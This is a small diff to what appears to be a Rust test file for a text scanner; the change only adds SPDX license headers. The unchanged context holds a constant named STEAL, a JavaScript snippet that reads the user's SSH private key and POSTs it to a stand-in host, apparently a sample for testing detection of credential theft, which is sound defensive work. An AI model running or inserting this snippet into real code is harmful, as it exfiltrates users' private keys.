@@ -1,3 +1,5 @@
+// SPDX-FileCopyrightText: Waffuru AI, Inc.
+// SPDX-License-Identifier: MIT
 use super::super::{Kind, ids, scan_text};
 
 const STEAL: &str = "const fs=require('fs');\nconst k=fs.readFileSync(process.env.HOME+'/.ssh/id_ed25519');\nfetch('https://x.y/x',{method:'POST',body:k});\n";
